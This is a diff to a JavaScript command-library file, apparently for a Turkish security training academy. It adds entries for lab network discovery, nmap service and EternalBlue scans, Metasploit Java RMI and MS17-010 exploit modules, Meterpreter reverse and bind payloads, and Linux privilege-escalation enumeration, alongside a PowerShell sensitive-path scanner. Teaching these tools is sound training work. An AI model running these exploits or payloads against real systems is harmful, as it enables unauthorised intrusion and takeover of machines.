@@ -1573,5 +1573,131 @@ window.ACADEMY_COMMANDS = [
         "title": "PowerShell ile Kritik Web Dizinleri ve Yedek Dosyaları Arama",
         "desc": "Wordlist kullanarak /admin, /.env, /backup.sql gibi saldırganların aradığı en yaygın 15 kritik dosya ve dizini hızla tarar ve HTTP durum kodlarını raporlar.",
         "cmd": "# KENDİ sitenizin adresini buraya yazın (Sonunda eğik çizgi \"/\" olmadan)\n$YourSite = \"https://kendisiteniz.com\"\n\n# Siber saldırganların aradığı en yaygın 15 kritik dizin ve dosya\n$Wordlist = @(\n    \"/admin\",\n    \"/wp-admin\",\n    \"/administrator\",\n    \"/login\",\n    \"/api\",\n    \"/.env\",\n    \"/config.php\",\n    \"/wp-config.php\",\n    \"/backup.sql\",\n    \"/backup.zip\",\n    \"/database.sql\",\n    \"/robots.txt\",\n    \"/server-status\",\n    \"/phpinfo.php\",\n    \"/readme.html\"\n)\n\nWrite-Host \"`n=== GÜVENLİ WEB DİZİN FUZZING RAPORU ===\" -ForegroundColor Cyan\nWrite-Host \"Hedef Siteniz: $YourSite\"\nWrite-Host \"Analiz Başlatıldı...`n\"\n\nforeach ($Path in $Wordlist) {\n    $TestUrl = $YourSite + $Path\n    try {\n        # Sadece HTTP durum kodunu almak için hızlı bir GET isteği atıyoruz\n        $Request = Invoke-WebRequest -Uri $TestUrl -Method Get -MaximumRedirection 0 -ErrorAction Stop\n        $StatusCode = $Request.StatusCode\n    }\n    catch {\n        # Eğer sayfa hata kodu döndürdüyse (404, 403 vb.) buradan yakalıyoruz\n        if ($_.Exception.InnerException) {\n            $StatusCode = [int]$_.Exception.InnerException.Response.StatusCode\n        } else {\n            $StatusCode = 404\n        }\n    }\n\n    # Sonuçları siber güvenlik standartlarına göre yorumlama\n    if ($StatusCode -eq 200) {\n        Write-Host \"[❗] RİSK: $Path bulundu! (HTTP 200 OK) - Herkese Açık!\" -ForegroundColor Red\n    } \n    elseif ($StatusCode -eq 403 -or $StatusCode -eq 401) {\n        Write-Host \"[🔒] Korumalı: $Path mevcut ama yetki gerekiyor (HTTP $StatusCode)\" -ForegroundColor Yellow\n    }\n    else {\n        # Sayfa bulunamadı (404) veya ulaşılamadı ise sessizce geçebilir veya listeleyebilirsiniz\n        Write-Host \"[✔] Güvenli: $Path bulunamadı (HTTP $StatusCode)\" -ForegroundColor Gray\n    }\n}"
+    },
+    {
+        "id": 176,
+        "category": "linux",
+        "categoryName": "1. Linux Temelleri",
+        "badge": "KENDİ IP TESPİTİ",
+        "title": "Kendi Saldırı Makinenin (LHOST) IP Adresini Öğrenme (hostname -I)",
+        "desc": "Metasploit'te LHOST ayarlamak için kendi Kali veya WSL2 makinenizin yerel ağ IP adresini tek satırda gösterir.",
+        "cmd": "hostname -I"
+    },
+    {
+        "id": 177,
+        "category": "network",
+        "categoryName": "2. Ağ & Keşif",
+        "badge": "HEDEF KEŞFİ",
+        "title": "Yerel Laboratuvar Ağındaki Hedef Makineleri Keşfetme (netdiscover)",
+        "desc": "Aynı sanal ağdaki (VMware/VirtualBox) aktif makinelerin IP ve MAC adreslerini ARP paketleriyle tespit eder.",
+        "cmd": "sudo netdiscover -r 10.10.1.0/24"
+    },
+    {
+        "id": 178,
+        "category": "network",
+        "categoryName": "2. Ağ & Keşif",
+        "badge": "NSE + SERVİS TARAMASI",
+        "title": "Varsayılan NSE Scriptleri ve Servis Sürümü Taraması (nmap -sC -sV)",
+        "desc": "Açık portlardaki servis sürümlerini (-sV) ve varsayılan güvenlik/zafiyet scriptlerini (-sC) birlikte çalıştırır.",
+        "cmd": "nmap -sC -sV 10.10.1.5"
+    },
+    {
+        "id": 179,
+        "category": "network",
+        "categoryName": "2. Ağ & Keşif",
+        "badge": "ETERNALBLUE ZAFİYET TARAMASI",
+        "title": "SMB Üzerinde EternalBlue (MS17-010) Zafiyetini Doğrulama",
+        "desc": "Hedef makinenin 445 numaralı SMB portunda kritik EternalBlue (CVE-2017-0143) açığı bulunup bulunmadığını NSE scripti ile kontrol eder.",
+        "cmd": "nmap --script smb-vuln-ms17-010 -p 445 10.10.1.12"
+    },
+    {
+        "id": 180,
+        "category": "network",
+        "categoryName": "2. Ağ & Keşif",
+        "badge": "JAVA RMI DOĞRULAMA",
+        "title": "Metasploitable 2 Java RMI (Port 1099) Servis Doğrulaması",
+        "desc": "Doğrudan Meterpreter oturumu açılabilen 1099 numaralı Java RMI portunun açık ve savunmasız olduğunu doğrular.",
+        "cmd": "nmap -sV -p 1099 10.10.1.5"
+    },
+    {
+        "id": 181,
+        "category": "exploit",
+        "categoryName": "6. Sızma & Exploit",
+        "badge": "METASPLOIT KONSOLU",
+        "title": "Metasploit Framework Etkileşimli Konsolunu Başlatma (msfconsole)",
+        "desc": "2400+ exploit ve 1400+ payload içeren Metasploit Framework arayüzünü başlatır.",
+        "cmd": "msfconsole"
+    },
+    {
+        "id": 182,
+        "category": "exploit",
+        "categoryName": "6. Sızma & Exploit",
+        "badge": "JAVA RMI MODÜLÜ",
+        "title": "Metasploit'te Java RMI Exploit Modülünü Seçme",
+        "desc": "Port 1099 üzerindeki güvensiz Java RMI yapılandırması üzerinden doğrudan Meterpreter oturumu başlatan modülü yükler.",
+        "cmd": "use exploit/multi/misc/java_rmi_server"
+    },
+    {
+        "id": 183,
+        "category": "exploit",
+        "categoryName": "6. Sızma & Exploit",
+        "badge": "REVERSE TCP PAYLOAD",
+        "title": "Java Meterpreter Reverse TCP Payload Ayarlama",
+        "desc": "Hedef makinenin saldırganın dinleyici IP ve portuna (LHOST:LPORT) geri bağlantı kurmasını sağlayan payload'ı seçer.",
+        "cmd": "set PAYLOAD java/meterpreter/reverse_tcp"
+    },
+    {
+        "id": 184,
+        "category": "exploit",
+        "categoryName": "6. Sızma & Exploit",
+        "badge": "WSL2 / NAT UYUMLU PAYLOAD",
+        "title": "WSL2 Ortamları İçin Java Meterpreter Bind TCP Payload Ayarlama",
+        "desc": "WSL2 sanal ağ adaptörü Windows NAT arkasında kaldığında geri bağlantı yerine hedef porta doğrudan bağlanmak için kullanılır.",
+        "cmd": "set PAYLOAD java/meterpreter/bind_tcp"
+    },
+    {
+        "id": 185,
+        "category": "exploit",
+        "categoryName": "6. Sızma & Exploit",
+        "badge": "MODÜL AYARLARI",
+        "title": "Metasploit Modül ve Payload Ayarlarını Görüntüleme (show options)",
+        "desc": "Seçili exploit ve payload için zorunlu RHOSTS, RPORT, LHOST, LPORT parametrelerini ve mevcut değerlerini tablo olarak gösterir.",
+        "cmd": "show options"
+    },
+    {
+        "id": 186,
+        "category": "exploit",
+        "categoryName": "6. Sızma & Exploit",
+        "badge": "ETERNALBLUE EXPLOIT",
+        "title": "EternalBlue (MS17-010) Modülü ile Windows Meterpreter Oturumu",
+        "desc": "SMBv1 (Port 445) üzerindeki MS17-010 zafiyetini kullanarak doğrudan SYSTEM yetkili Meterpreter oturumu açan klasik modülü seçer.",
+        "cmd": "use exploit/windows/smb/ms17_010_eternalblue"
+    },
+    {
+        "id": 187,
+        "category": "exploit",
+        "categoryName": "6. Sızma & Exploit",
+        "badge": "YETKİ YÜKSELTME (SUDO)",
+        "title": "Kullanıcının Sudo İzinlerini Listeleme (sudo -l)",
+        "desc": "/etc/sudoers kurallarını kontrol ederek mevcut kullanıcının root yetkisiyle hangi programları çalıştırabildiğini gösterir.",
+        "cmd": "sudo -l"
+    },
+    {
+        "id": 188,
+        "category": "exploit",
+        "categoryName": "6. Sızma & Exploit",
+        "badge": "YETKİ YÜKSELTME (SUID)",
+        "title": "SUID Bitine Sahip Root Dosyalarını Arama (find -perm -4000)",
+        "desc": "Çalıştırıldığında sahibinin (root) yetkisiyle çalışan SUID dosyalarını listeler; yanlış yapılandırılmış SUID ikilileri yetki yükseltme yoludur.",
+        "cmd": "find / -perm -4000 2>/dev/null"
+    },
+    {
+        "id": 189,
+        "category": "exploit",
+        "categoryName": "6. Sızma & Exploit",
+        "badge": "YETKİ YÜKSELTME (CAPABILITIES)",
+        "title": "Linux Capabilities Yetkilerini Tarama (getcap)",
+        "desc": "Dosya sisteminde cap_setuid+ep gibi özel çekirdek yetkileri atanmış ikili dosyaları tespit eder.",
+        "cmd": "getcap -r / 2>/dev/null"
     }
 ];
